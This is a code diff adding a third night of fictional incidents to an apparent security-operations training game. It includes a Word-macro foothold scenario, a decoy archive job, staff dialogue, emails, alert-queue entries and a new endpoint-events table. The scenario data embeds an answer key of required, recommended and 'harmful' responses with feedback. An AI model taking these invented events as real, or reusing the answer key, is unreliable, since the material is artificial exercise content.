+             "why": "Teams updating itself at lunchtime, as it does."},
+            {"label": "The archive job on FS-01", "row_ids": ids["archive_renames"],
+             "why": "A different device and a different alert (ALR-10488)."},
+        ],
+        "responses": {
+            "required": ["isolate_host"],
+            "recommended": ["reset_password", "revoke_sessions", "block_sender", "escalate"],
+            "harmful": {
+                "tune_rule": "This rule just caught a real attack. Tuning it would blind you to the next one.",
+            },
+            "why": {
+                "isolate_host": "Cuts the attacker's script off from its server and stops it reaching anything else.",
+                "reset_password": "The macro ran as Jon: assume anything his session could reach is exposed.",
+                "revoke_sessions": "Any tokens the attacker grabbed from the laptop stop working.",
+                "block_sender": "Stops more lures from the fake summit domain.",
+                "escalate": "An attacker with a foothold on a company laptop is exactly what the shift lead wants to be woken for.",
+            },
+        },
+        "feedback": {
+            "TruePositive": "A real foothold: a macro, a planted scheduled task, a download at 3 am and discovery commands.",
+            "BenignPositive": "Not benign: Word started hidden PowerShell from a document emailed by a look-alike domain, and "
+                              "tonight it ran discovery commands.",
+            "FalsePositive": "The rule fired on things that really happened, and they were malicious: True Positive.",
+        },
+        "lead_reactions": [
+            {"when": {"correct": False},
+             "text": "{chosen}? A Word macro started hidden PowerShell, planted a scheduled task, and tonight it pulled a script "
+                     "and went looking for admins. That's an attacker with a foothold. I'm isolating the laptop now."},
+            {"when": {"missed": "isolate_host"},
+             "text": "You called it, but the laptop's still on the network with that task calling home every night. I'm "
+                     "isolating it remotely. Contain first, write notes after."},
+            {"when": {"picked": "tune_rule"},
+             "text": "Good containment, but don't ask to tune the rule that just caught a real attacker."},
+            {"when": {"picked": "escalate"},
+             "text": "Thanks for the page. That's exactly what I want to be pulled out of a party for. Jon's laptop is isolated; "
+                     "I'll call him in the morning."},
+            {"when": {}, "text": "Good catch, and isolating the laptop was right. For an active foothold, page me next time, birthday or not."},
+        ],
+        "carry": [
+            {"when": {"correct": False}, "set": "jon_compromise_missed",
+             "note": "A real foothold on Jon's laptop was closed as harmless; it stayed online for the rest of the night."},
+            {"when": {"correct": True, "missed": "isolate_host"}, "set": "jon_foothold_live",
+             "note": "Jon's laptop stayed on the network until Morgan isolated it."},
+            {"when": {"correct": True, "picked": "isolate_host"}, "set": "jon_contained",
+             "note": "Jon's laptop was isolated before the attacker could move on."},
+            {"when": {"not_picked": "block_sender"}, "set": "summit_domain_open",
+             "note": "The fake summit domain wasn't blocked, so it can still send lures."},
+        ],
+    }
+
+
+def night3_people():
+    return {
+        "lead_intro": {
+            "lines": [
+                {"text": "Saturday night, {name}. Weekends are usually quiet. I'm on call, but I'm at my sister's birthday, so "
+                         "page me if something's real, not just loud."},
+                {"if": "mei_warned", "text": "Before I forget: Finance held the Northgate payment because you warned Mei. "
+                                             "That's a real save."},
+                {"if": "mei_not_warned", "text": "Bad news from Friday: the Northgate payment went to the attacker's bank "
+                                                 "details. The bank's trying to recall it. A warning to Mei would have stopped it."},
+                {"if": "aisha_token_live", "text": "And IT found the attacker searched Aisha's mailbox for an hour before her "
+                                                   "sessions were revoked."},
+            ],
+            "replies": [
+                {"label": "Got it.", "answer": "Thanks. IT plugged the laptops' and servers' endpoint events into Nightjar on "
+                                               "Friday, so there's more to search tonight."},
+                {"label": "Any advice?", "answer": "A loud alert isn't always a real one, and a quiet one isn't always harmless. "
+                                                   "Read the evidence, not the severity."},
+            ],
+        },
+        "room": {
+            "lines": {"server": "Server room. Badge access only. Through the door you can hear the fans working hard tonight."},
+            "dev": {
+                "greetings": [
+                    {"if": "dev_locked_out", "text": "Evening. No lock-outs tonight, yeah? The weekend trucks run to a tight schedule."},
+                    {"after": "ALR-10491", "text": "Two alerts at once? Rather you than me."},
+                    {"text": "Saturday shift. The weekend trucks are lighter, so it's just me, Ellie and the forklift."},
+                ],
+                "topics": [
+                    {"after": "ALR-10488", "label": "Is the server room all right?",
+                     "text": "The fans have been screaming since about two. Owen said he'd be moving old dispatch files into "
+                             "the archive this weekend, so I reckon that's it. The dispatch share's been slow, mind."},
+                    {"after": "ALR-10491", "label": "Seen Jon this week?",
+                     "text": "Jon from Sales? He was in on Friday evening, buzzing about speaking at some Dublin summit. Showed "
+                             "me the agenda they'd sent him. Said it took ages to open and asked him to enable something."},
+                    {"label": "Busy week?",
+                     "text": "For us? Same as ever. I hear you lot had a proper week, though. Phishing, Iceland, all sorts."},
+                    COFFEE_TOPIC,
+                ],
+            },
+        },
+    }
+
+
 # --- Mail, queue, people -------------------------------------------------------------------
 
 def all_mail():
@@ -1102,6 +1572,44 @@ def all_mail():
          "body": "The quarter-end supplier payment run is on Friday 11 December at 10:00 UTC. Please send approved "
                  "invoices to Accounts Payable by Thursday 17:00.\n\nReminder: any change to a supplier's bank details "
                  "must be confirmed by phone with the supplier before it is made.\n\nFinance"},
+        {"id": "m-16", "from": "IT Service Desk", "to": "SOC team", "time": "2026-12-11T10:15:00Z",
+         "subject": "INC-5521 closed: Tom's phone",
+         "body": "Tom removed the old account from his phone this morning and the failed sign-ins have stopped. Closing "
+                 "INC-5521. Thanks for your patience, SOC.\n\nIT Service Desk"},
+        {"id": "m-17", "from": "IT Service Desk", "to": "SOC team", "time": "2026-12-11T12:05:00Z",
+         "subject": "Endpoint events are now in Nightjar",
+         "body": "From today, endpoint events from company laptops, kiosks and servers are searchable in Nightjar: programs "
+                 "that start, files created and renamed, scheduled tasks, and network connections. Data starts from 12:00 "
+                 "today. The file server FS-01 and the warehouse kiosk are included.\n\nIT Service Desk"},
+        {"id": "m-18", "unless": "geo_rule_untuned", "from": "Priya Shah", "to": "SOC team", "time": "2026-12-12T02:28:00Z",
+         "subject": "Shift handover, Sat 12 Dec",
+         "body": "Evening, night shift!\n\n- ALR-10488 came in right before handover: a High on FS-01 that looks like "
+                 "ransomware. I didn't touch it.\n- IT plugged endpoint events into Nightjar this afternoon, so there's a lot "
+                 "more to search now.\n- Tom's phone is fixed, INC-5521 is closed.\n- Weekend: Dev and Ellie are on the "
+                 "warehouse night shift as usual.\n\nHave a good one,\nPriya"},
+        {"id": "m-19", "if": "geo_rule_untuned", "from": "Priya Shah", "to": "SOC team", "time": "2026-12-12T02:28:00Z",
+         "subject": "Shift handover, Sat 12 Dec",
+         "body": "Evening, night shift!\n\n- ALR-10488 came in right before handover: a High on FS-01 that looks like "
+                 "ransomware. I didn't touch it.\n- IT plugged endpoint events into Nightjar this afternoon, so there's a lot "
+                 "more to search now.\n- The Iceland alerts were still coming in today, so I've asked detection engineering "
+                 "to tune the rule myself.\n- Tom's phone is fixed, INC-5521 is closed.\n- Weekend: Dev and Ellie are on "
+                 "the warehouse night shift as usual.\n\nHave a good one,\nPriya"},
+        {"id": "m-20", "if": "mei_not_warned", "from": "Finance", "to": "SOC team", "time": "2026-12-11T16:20:00Z",
+         "subject": "Northgate payment sent to the wrong account",
+         "body": "Northgate Freight called this afternoon: they haven't received payment for INV-88190 (48,600 GBP). Our "
+                 "payment run sent it to new bank details that Procurement updated on Friday morning, after an email that "
+                 "appeared to come from Aisha. The bank is trying to recall the payment. Please confirm whether this is "
+                 "linked to the account compromise this week.\n\nFinance"},
+        {"id": "m-21", "if": "mei_warned", "from": "Finance", "to": "SOC team", "time": "2026-12-11T11:10:00Z",
+         "subject": "Northgate payment held",
+         "body": "Mei held the Northgate Freight payment this morning after the SOC warned her that the 'new bank details' "
+                 "email from Aisha's account was fake. She called Northgate on their usual number: their bank details "
+                 "haven't changed. Thank you, night shift.\n\nFinance"},
+        {"id": "m-22", "if": "aisha_token_live", "from": "IT Service Desk", "to": "SOC team", "time": "2026-12-11T09:30:00Z",
+         "subject": "Aisha's mailbox: what the attacker saw",
+         "body": "Follow-up on ALR-10471: the attacker's stolen session stayed active for about an hour after the alert, "
+                 "until it was revoked. In that time it searched Aisha's mailbox for 'invoice', 'bank' and 'payment'. We're "
+                 "reviewing which messages were opened.\n\nIT Service Desk"},
     ]
 
 
@@ -1130,6 +1638,16 @@ QUEUE = [
     {"id": "ALR-10466", "title": "Sign-in from a country not seen: aisha.karim", "severity": "Medium",
      "status": "Closed", "owner": "Priya Shah", "created": "2026-12-10T17:47:31Z",
      "classification": "BenignPositive", "note": "Frankfurt sign-in. User didn't answer; probably a VPN. Closing."},
+    {"id": "ALR-10478", "if": "mei_warned", "title": "User-reported phishing: Re: Northgate Freight - updated bank details",
+     "severity": "Medium", "status": "Closed", "owner": "Jordan Lee", "created": "2026-12-11T08:52:10Z",
+     "classification": "TruePositive", "note": "Mei reported it after the night shift's warning. Linked to ALR-10471."},
+    {"id": "ALR-10483", "title": "New scheduled task on a server: FS-01", "severity": "Low", "status": "Closed",
+     "owner": "Jordan Lee", "created": "2026-12-11T13:50:40Z", "classification": "BenignPositive",
+     "note": "Owen setting up an archive job for Saturday night. Expected."},
+    {"id": "ALR-10486", "if": "mei_not_warned", "title": "Supplier bank details changed: Northgate Freight",
+     "severity": "Medium", "status": "Closed", "owner": "Jordan Lee", "created": "2026-12-11T16:31:02Z",
+     "classification": "TruePositive",
+     "note": "Changed by Procurement after a fraudulent email from Aisha's account. Payment already sent. Escalated to Finance."},
 ]
 
 COFFEE_TOPIC = {"label": "How's the coffee?",
@@ -1235,11 +1753,18 @@ TABLE_INFO = {
                        "columns": ["ChangeId", "Title", "Owner", "WindowStart", "WindowEnd", "Status", "Details"],
                        "summary_columns": ["ChangeId", "Title", "Owner", "WindowStart", "Status"]},
     "EmailEvents": {"description": "One row per email delivered to or sent from company mailboxes.",
-                    "columns": ["TimeGenerated", "SenderAddress", "RecipientAddress", "Subject", "DeliveryAction", "UrlCount"],
+                    "columns": ["TimeGenerated", "SenderAddress", "RecipientAddress", "Subject", "DeliveryAction", "UrlCount",
+                                "AttachmentName"],
                     "summary_columns": ["TimeGenerated", "SenderAddress", "RecipientAddress", "Subject"]},
     "UrlClickEvents": {"description": "Clicks on links in email, with the safe-links verdict.",
                        "columns": ["TimeGenerated", "AccountUpn", "Url", "ActionType"],
                        "summary_columns": ["TimeGenerated", "AccountUpn", "Url", "ActionType"]},
+    "DeviceEvents": {"description": "Endpoint events from company devices: programs started, files created or renamed, "
+                                    "scheduled tasks, network connections. Collected from Fri 11 Dec, 12:00.",
+                     "columns": ["TimeGenerated", "DeviceName", "ActionType", "AccountName", "FileName", "FolderPath",
+                                 "CommandLine", "InitiatingProcess", "RemoteIP", "Details"],
+                     "summary_columns": ["TimeGenerated", "DeviceName", "ActionType", "FileName", "InitiatingProcess"],
+                     "since_night": 3},
     "MailboxAuditLogs": {"description": "Changes to mailbox settings: rules, permissions, auto-replies.",
                          "columns": ["TimeGenerated", "UserId", "Operation", "ClientIP", "Details"],
                          "summary_columns": ["TimeGenerated", "UserId", "Operation", "ClientIP", "Details"]},
@@ -1253,11 +1778,13 @@ def build_night(night, prev_clock, tables, incidents, people, analyst="j.doe"):
     ch_rows, _ = change_rows(clock)
     night_tables = {}
     for name, info in TABLE_INFO.items():
+        if info.get("since_night", 1) > night["number"]:
+            continue  # Not connected to the SIEM yet.
         if name == "ChangeRequests":
             rows = ch_rows
         else:
             rows = [r for r in tables[name] if "TimeGenerated" not in r or r["TimeGenerated"] < end]
-        night_tables[name] = dict(info, rows=rows)
+        night_tables[name] = {k: v for k, v in info.items() if k != "since_night"} | {"rows": rows}
     mail = []
     for m in all_mail():
         if m["time"] >= clock:
@@ -1268,12 +1795,13 @@ def build_night(night, prev_clock, tables, incidents, people, analyst="j.doe"):
         mail.append(m)
     queue = [q for q in QUEUE if q["created"] < clock and (not prev_clock or q["created"] >= prev_clock)]
     queue.sort(key=lambda q: q["created"], reverse=True)
-    # Evidence must exist tonight; decoys shared between nights are trimmed to tonight's rows.
+    # Tags span the whole week, so evidence and decoys are trimmed to tonight's rows. Every
+    # task must keep some evidence (the tests also check it was logged before its alert).
     known = {r["_id"] for t in night_tables.values() for r in t["rows"]} | {m["id"] for m in mail}
     for inc in incidents:
         for cp in inc["checkpoints"]:
-            missing = [i for i in cp["row_ids"] if i not in known]
-            assert not missing, f"{inc['id']}/{cp['id']}: evidence not in {night['id']}: {missing}"
+            cp["row_ids"] = [i for i in cp["row_ids"] if i in known]
+            assert cp["row_ids"], f"{inc['id']}/{cp['id']}: no evidence in {night['id']}"
         for d in inc["decoys"]:
             d["row_ids"] = [i for i in d["row_ids"] if i in known]
             assert d["row_ids"], f"{inc['id']}: decoy '{d['label']}' has no rows in {night['id']}"
@@ -1304,6 +1832,9 @@ def main():
     story_aisha(w)
     story_owen(w)
     story_nadia(w)
+    story_endpoints(w)
+    story_archive(w)
+    story_jon(w)
     tables, ids = w.finish()
     _, ch_ids = change_rows("")
     ids.update(ch_ids)
@@ -1313,6 +1844,8 @@ def main():
         build_night(NIGHTS[1], "2026-12-10T02:31:00Z", tables,
                     [incident_tom(ids, tables), incident_aisha(ids), incident_owen(ids), incident_nadia(ids)],
                     night2_people()),
+        build_night(NIGHTS[2], "2026-12-11T02:31:00Z", tables, [incident_archive(ids), incident_jon(ids)],
+                    night3_people()),
     ]
     OUT_DIR.mkdir(parents=True, exist_ok=True)
     for shift in nights:
